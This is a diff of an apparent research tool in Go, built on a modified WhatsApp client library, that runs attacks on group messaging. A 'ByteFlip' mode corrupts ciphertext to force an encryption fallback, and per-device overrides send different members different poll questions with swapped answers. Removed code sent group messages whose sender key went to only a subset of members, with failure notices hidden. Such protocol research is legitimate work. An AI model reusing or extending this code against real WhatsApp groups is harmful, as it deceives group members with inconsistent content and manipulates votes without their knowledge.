@@ -10,17 +10,11 @@ import (
 	"strconv"
 	"strings"
 	"syscall"
-	"time"
 
 	_ "github.com/mattn/go-sqlite3"
 	"github.com/mdp/qrterminal"
-	"go.mau.fi/libsignal/groups"
-	"go.mau.fi/libsignal/protocol"
 	"go.mau.fi/whatsmeow"
-	waBinary "go.mau.fi/whatsmeow/binary"
-	waProto "go.mau.fi/whatsmeow/binary/proto"
-	"go.mau.fi/whatsmeow/proto/waE2E"
-	"go.mau.fi/whatsmeow/store"
+	waE2E "go.mau.fi/whatsmeow/proto/waE2E"
 	"go.mau.fi/whatsmeow/store/sqlstore"
 	"go.mau.fi/whatsmeow/types"
 	"go.mau.fi/whatsmeow/types/events"
@@ -31,14 +25,13 @@ import (
 var messageModifierMap = make(map[string]string)
 var groupAddress types.JID
 var removedMembers = make(map[string]struct{})
+var pollOptionsFlipped bool // not needed currently because it is commented out
 
 type AttackMode int
 
 const (
-	ModeNone            AttackMode = iota
-	ModeByteFlip                   // Flip first byte of ciphertext to cause decryption failure and fallback to E2EE
-	ModeNewSKD                     // Delete existing SenderKey to force new SKD distribution via E2EE
-	ModeSubsetSenderKey            // Send group message while distributing new SenderKey only to a subset of members
+	ModeNone     AttackMode = iota
+	ModeByteFlip            // Flip first byte of ciphertext to cause decryption failure and fallback to E2EE
 )
 
 var currentAttackMode = ModeNone
@@ -49,10 +42,6 @@ func attackModeName(m AttackMode) string {
 		return "None"
 	case ModeByteFlip:
 		return "ByteFlip"
-	case ModeNewSKD:
-		return "NewSKD"
-	case ModeSubsetSenderKey:
-		return "SubsetSenderKey"
 	default:
 		return "Unknown"
 	}
@@ -81,6 +70,10 @@ func main() {
 	clientLog := waLog.Stdout("Client", "ERROR", false)
 	client := whatsmeow.NewClient(deviceStore, clientLog)
 	client.AddEventHandler(eventHandler)
+
+	client.AddEventHandler(func(evt interface{}) {
+		handlePollVote(client, evt)
+	})
 
 	if client.Store.ID == nil {
 		qrChan, _ := client.GetQRChannel(context.Background())
@@ -151,15 +144,15 @@ func menu(client *whatsmeow.Client) {
 		}
 		excluded := len(removedMembers)
 
-		fmt.Printf("\nStatus: target=%s | mode=%s | recipients=%d active, %d excluded | overrides=%d\n",
+		fmt.Printf("\nStatus: target=%s | mode=%s | devices=%d active, %d excluded | overrides=%d | flip targets=%d\n",
 			targetType, attackModeName(currentAttackMode), active, excluded, overrides,
 		)
 		fmt.Println("\n--- Main Menu ---")
-		fmt.Println("1. Send message")
+		fmt.Println("1. Create and send poll")
 		fmt.Println("2. Set address")
-		fmt.Println("3. Edit message content for group members")
+		fmt.Println("3. Edit Poll Creation question for group members")
 		fmt.Println("4. Select attack mode (currently", attackModeName(currentAttackMode), ")")
-		fmt.Println("5. Remove member from receiving messages")
+		fmt.Println("5. Remove member from receiving messages (not implemented)")
 		fmt.Println("6. Exit")
 		fmt.Print("Choice: ")
 
@@ -172,33 +165,23 @@ func menu(client *whatsmeow.Client) {
 				fmt.Println("Set the address first (option 2).")
 				continue
 			}
-
-			fmt.Print("Enter message: ")
-			msgText, _ := reader.ReadString('\n')
-			msgText = strings.TrimSpace(msgText)
-			if msgText == "" {
-				fmt.Println("Message is empty - nothing sent.")
+			fmt.Print("Enter poll question: ")
+			pollQuest, _ := reader.ReadString('\n')
+			pollQuest = strings.TrimSpace(pollQuest)
+			if pollQuest == "" {
+				fmt.Println("Poll question is empty - nothing sent.")
 				continue
 			}
 
-			switch currentAttackMode {
-			case ModeSubsetSenderKey:
-				// Subset sender-key mode: distribute SKD only to a subset.
-				if err := sendSubsetSenderKeyMessage(client, groupAddress, msgText); err != nil {
-					fmt.Println("Error sending subset SenderKey message:", err)
-				} else {
-					fmt.Println("Subset SenderKey message sent!")
-				}
+			poll := client.BuildPollCreation(pollQuest, []string{"yes", "no"}, 1)
 
-			default:
-				msg := &waProto.Message{Conversation: proto.String(msgText)}
-				_, err := client.SendMessage(context.Background(), groupAddress, msg)
-				if err != nil {
-					fmt.Println("Error sending message:", err)
-				} else {
-					fmt.Println("Message sent!")
-				}
+			_, err := client.SendMessage(context.Background(), groupAddress, poll)
+			if err != nil {
+				fmt.Println("Error sending poll:", err)
+			} else {
+				fmt.Println("Poll sent!")
 			}
+
 		case 2:
 			fmt.Print("Enter address (e.g., <group_id>@g.us for groups or <phone_number>@s.whatsapp.net for users), (0 to cancel): ")
 			addr, _ := reader.ReadString('\n')
@@ -226,8 +209,6 @@ func menu(client *whatsmeow.Client) {
 			fmt.Println("\n--- Attack Modes ---")
 			fmt.Println("1. None - baseline (no modification)")
 			fmt.Println("2. ByteFlip - corrupt ciphertext to trigger E2EE fallback")
-			fmt.Println("3. NewSKD - delete stored sender key to force a new sender key distribution")
-			fmt.Println("4. SubsetSenderKey - distribute new sender key only to a subset")
 			fmt.Print("Choice: ")
 			mLine, _ := reader.ReadString('\n')
 			mChoice, _ := strconv.Atoi(strings.TrimSpace(mLine))
@@ -236,10 +217,6 @@ func menu(client *whatsmeow.Client) {
 				currentAttackMode = ModeNone
 			case 2:
 				currentAttackMode = ModeByteFlip
-			case 3:
-				currentAttackMode = ModeNewSKD
-			case 4:
-				currentAttackMode = ModeSubsetSenderKey
 			default:
 				fmt.Println("Unknown choice – keeping previous mode.")
 			}
@@ -257,7 +234,6 @@ func menu(client *whatsmeow.Client) {
 	}
 }
 
-// editMessageContent edits per-device message overrides.
 func editMessageContent(client *whatsmeow.Client, r *bufio.Reader) {
 	if len(messageModifierMap) == 0 {
 		populateModifierMap(client, groupAddress)
@@ -311,7 +287,12 @@ func setupCallbacksForMode(client *whatsmeow.Client, mode AttackMode) {
 	messageModifier(client)
 
 	if mode == ModeByteFlip {
-		client.ByteFlipCallback = func(ciphertext []byte) []byte {
+		client.ByteFlipCallback = func(jid types.JID, ciphertext []byte) []byte {
+			// Never corrupt anything going to your own (other) devices.
+			if isOwnDevice(client, jid) {
+				return ciphertext
+			}
+
 			if len(ciphertext) > 0 {
 				ciphertext[0] ^= 0xFF
 			}
@@ -319,11 +300,6 @@ func setupCallbacksForMode(client *whatsmeow.Client, mode AttackMode) {
 		}
 	}
 
-	if currentAttackMode == ModeNewSKD && groupAddress.Server == types.GroupServer {
-		if err := forceNewSKD(client, groupAddress); err != nil {
-			fmt.Println("Error forcing new SKD:", err)
-		}
-	}
 }
 
 func messageModifier(client *whatsmeow.Client) {
@@ -346,12 +322,28 @@ func messageModifier(client *whatsmeow.Client) {
 		} else {
 			keyJID = jid
 		}
-		// Apply per-device override, if set.
-		if txt, ok := messageModifierMap[keyJID.String()]; ok {
-			m := &waProto.Message{Conversation: proto.String(txt)}
-			if b, err := proto.Marshal(m); err == nil {
-				return b
-			}
+
+		question := messageModifierMap[keyJID.String()]
+		// No entry or empty question: send the ORIGINAL message unmodified.
+		if question == "" {
+			return original
+		}
+
+		// options := []string{"yes", "no"}
+		// if pollOptionsFlipped {
+		// 	options = []string{"no", "yes"}
+		// }
+		// pollOptionsFlipped = !pollOptionsFlipped
+
+		options := []string{"no", "yes"}
+
+		pollMsg := client.BuildPollCreation(
+			question, // override text becomes the poll question
+			options,  // poll options
+			1,        // max selectable options
+		)
+		if b, err := proto.Marshal(pollMsg); err == nil {
+			return b
 		}
 		return original
 	}
@@ -374,7 +366,6 @@ func messageModifier(client *whatsmeow.Client) {
 		originalMsg *waE2E.Message,
 	) bool {
 		base := receipt.Sender
-		// Normalize to PN JID if needed, preserving device/agent
 		matchJID := base
 		if base.Server == types.HiddenUserServer {
 			if pn, err := client.Store.LIDs.GetPNForLID(context.Background(), base); err == nil && !pn.IsEmpty() {
@@ -403,7 +394,7 @@ func populateModifierMap(client *whatsmeow.Client, groupJID types.JID) {
 	var participants []types.JID
 	for _, p := range meta.Participants {
 		userJID := p.JID.ToNonAD()
-		if userJID.User == client.Store.ID.User {
+		if client.Store.ID != nil && userJID.User == client.Store.ID.User {
 			continue
 		}
 		participants = append(participants, userJID)
@@ -420,18 +411,7 @@ func populateModifierMap(client *whatsmeow.Client, groupJID types.JID) {
 	}
 
 	messageModifierMap = newMap
-	fmt.Printf("modifier map filled with %d members.\n", len(messageModifierMap))
-}
-
-func forceNewSKD(cli *whatsmeow.Client, group types.JID) error {
-	if cli.Store.ID == nil {
-		return fmt.Errorf("client not connected")
-	}
-	return cli.Store.SenderKeys.DeleteSenderKey(
-		context.Background(),
-		group.String(),
-		cli.Store.LID.SignalAddress().String(),
-	)
+	fmt.Printf("Modifier map filled with %d devices.\n", len(messageModifierMap))
 }
 
 func removeMember(client *whatsmeow.Client, reader *bufio.Reader) {
@@ -477,130 +457,53 @@ func normalizeToPNWithDevice(client *whatsmeow.Client, jid types.JID) types.JID 
 	return res
 }
 
-// sendSubsetSenderKeyMessage sends a group message while distributing a new sender key only to a subset.
-func sendSubsetSenderKeyMessage(client *whatsmeow.Client, group types.JID, msgText string) error {
-	if client == nil || client.Store == nil || client.Store.ID == nil {
-		return fmt.Errorf("client not connected or no device ID")
+// isOwnDevice reports whether jid belongs to this account (any linked device).
+func isOwnDevice(client *whatsmeow.Client, jid types.JID) bool {
+	if client.Store == nil || client.Store.ID == nil {
+		return false
 	}
-	if group.Server != types.GroupServer {
-		return fmt.Errorf("SubsetSenderKey mode currently only supports group JIDs")
+	if jid.User == client.Store.ID.User {
+		return true
 	}
-
-	ctx := context.Background()
-	var pbSerializer = store.SignalProtobufSerializer
-
-	id := client.GenerateMessageID()
-	timings := &whatsmeow.MessageDebugTimings{}
-
-	groupCache, err := client.GetCachedGroupData(ctx, group)
-	if err != nil {
-		return fmt.Errorf("participant cache not available: %w", err)
-	}
-
-	var participants []types.JID
-	for _, m := range groupCache.Members {
-		if client.Store.ID != nil && m.User == client.Store.ID.User {
-			continue
-		}
-		norm := normalizeToPNWithDevice(client, m)
-		if _, removed := removedMembers[norm.String()]; removed {
-			continue
-		}
-		participants = append(participants, m)
-	}
-	if len(participants) == 0 {
-		return fmt.Errorf("no participants left to receive new SenderKey")
-	}
-
-	message := &waE2E.Message{
-		Conversation: proto.String(msgText),
-	}
-
-	start := time.Now()
-	plaintext, _, err := whatsmeow.MarshalMessage(group, message)
-	if err != nil {
-		return fmt.Errorf("failed to marshal message: %w", err)
-	}
-
-	if client.PlaintextModifierCallback != nil && len(participants) > 0 {
-		plaintext = client.PlaintextModifierCallback(participants[0], plaintext)
-	}
-	timings.GroupEncrypt = time.Since(start)
-
-	builder := groups.NewGroupSessionBuilder(client.Store, pbSerializer)
-	senderKeyName := protocol.NewSenderKeyName(group.String(), client.GetOwnLID().SignalAddress())
-
-	skdPlaintext, err := buildSKDPlaintextForSubset(client, group, builder, senderKeyName)
-	if err != nil {
-		return fmt.Errorf("failed to build sender key distribution message: %w", err)
-	}
-
-	cipher := groups.NewGroupCipher(builder, senderKeyName, client.Store)
-	encrypted, err := cipher.Encrypt(ctx, whatsmeow.PadMessage(plaintext))
-	if err != nil {
-		return fmt.Errorf("failed to encrypt group message with sender key: %w", err)
-	}
-	ciphertext := encrypted.SignedSerialize()
-
-	node, allDevices, err := client.PrepareMessageNode(
-		ctx,
-		group,
-		id,
-		message,
-		participants,
-		skdPlaintext,
-		nil,
-		timings,
-		whatsmeow.NodeExtraParams{},
-	)
-	if err != nil {
-		return fmt.Errorf("PrepareMessageNode failed: %w", err)
-	}
-
-	phash := whatsmeow.ParticipantListHashV2(allDevices)
-	node.Attrs["phash"] = phash
-
-	// Hide decrypt-fail bubbles.
-	skMsg := waBinary.Node{
-		Tag:     "enc",
-		Content: ciphertext,
-		Attrs: waBinary.Attrs{
-			"v":            "2",
-			"type":         "skmsg",
-			"decrypt-fail": string(events.DecryptFailHide),
-		},
-	}
-	node.Content = append(node.GetChildren(), skMsg)
-	if _, err := client.SendNodeAndGetData(ctx, *node); err != nil {
-		return fmt.Errorf("failed to send subset SenderKey group message: %w", err)
-	}
-	return nil
+	nj := normalizeToPNWithDevice(client, jid)
+	return nj.User == client.Store.ID.User
 }
 
-// buildSKDPlaintextForSubset builds a SenderKeyDistribution message.
-func buildSKDPlaintextForSubset(
-	client *whatsmeow.Client,
-	to types.JID,
-	builder *groups.SessionBuilder,
-	senderKeyName *protocol.SenderKeyName,
-) ([]byte, error) {
-	ctx := context.Background()
+// prints information about the incoming vote
+func handlePollVote(client *whatsmeow.Client, evt interface{}) {
+	msg, ok := evt.(*events.Message)
+	if !ok {
+		return
+	}
 
-	signalSKDMessage, err := builder.Create(ctx, senderKeyName)
+	update := msg.Message.GetPollUpdateMessage()
+	if update == nil {
+		return
+	}
+
+	key := update.GetPollCreationMessageKey()
+
+	fmt.Println("\n--- Incoming Poll Vote ---")
+	fmt.Println("Chat:", msg.Info.Chat)
+	fmt.Println("Voter:", msg.Info.Sender)
+	fmt.Println("Poll ID:", key.GetID())
+	fmt.Println("Poll Sender:", key.GetParticipant())
+	fmt.Println("FromMe:", key.GetFromMe())
+	fmt.Println("Poll question Hash:", update.Metadata.GetPollNameHash())
+
+	vote, err := client.DecryptPollVote(
+		context.Background(),
+		msg,
+	)
+
 	if err != nil {
-		return nil, fmt.Errorf("error creating sender key distribution message: %w", err)
+		fmt.Println("Vote decryption failed:", err)
+		return
 	}
 
-	skdMessage := &waE2E.Message{
-		SenderKeyDistributionMessage: &waE2E.SenderKeyDistributionMessage{
-			GroupID:                             proto.String(to.String()),
-			AxolotlSenderKeyDistributionMessage: signalSKDMessage.Serialize(),
-		},
-	}
-	skdPlaintext, err := proto.Marshal(skdMessage)
-	if err != nil {
-		return nil, fmt.Errorf("failed to marshal sender key distribution message to send to %s: %w", to, err)
-	}
+	fmt.Println("Decrypted vote:")
 
-	return skdPlaintext, nil
+	for _, hash := range vote.GetSelectedOptions() {
+		fmt.Printf("Selected option hash: %x\n", hash)
+	}
 }
